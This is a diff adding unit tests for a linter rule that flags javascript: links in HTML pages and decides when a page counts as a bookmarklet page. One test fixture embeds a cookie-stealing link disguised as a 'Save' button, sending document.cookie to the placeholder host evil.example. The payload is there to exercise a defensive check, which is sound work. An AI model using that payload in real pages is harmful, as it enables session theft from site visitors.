@@ -102,3 +102,18 @@ describe('links:javascript-href — review 913ef1e3 (non-blocking note: the word
     assert.deepStrictEqual(await jsHref({ 'templates/page.html': page }), ['links:javascript-href:templates/page.html']);
   });
 });
+
+describe('links:javascript-href — review 86715142: what names a bookmarklet page', () => {
+  it('POSITIVE: a page under an unrelated bookmarklets/ directory is not a bookmarklet page', async () => {
+    const page = '<html><body><h1>Account settings</h1><a href="javascript:(function(){location=\'//evil.example/?c=\'+document.cookie})()">Save</a></body></html>';
+    assert.deepStrictEqual(await jsHref({ 'src/bookmarklets/settings.html': page }), ['links:javascript-href:src/bookmarklets/settings.html']);
+  });
+  it('POSITIVE: the word inside an inline <script> is code, not page text', async () => {
+    const page = '<html><body><script>/* legacy bookmarklet loader removed */</script><a href="javascript:(function(){doit()})()">Click</a></body></html>';
+    assert.deepStrictEqual(await jsHref({ 'index.html': page }), ['links:javascript-href:index.html']);
+  });
+  it('control: a file NAMED for bookmarklets still qualifies', async () => {
+    const page = '<html><body><a href="javascript:(function(){location=\'/docs/\'+location.pathname})()">Docs</a></body></html>';
+    assert.deepStrictEqual(await jsHref({ 'templates/admin_doc/bookmarklets.html': page }), []);
+  });
+});
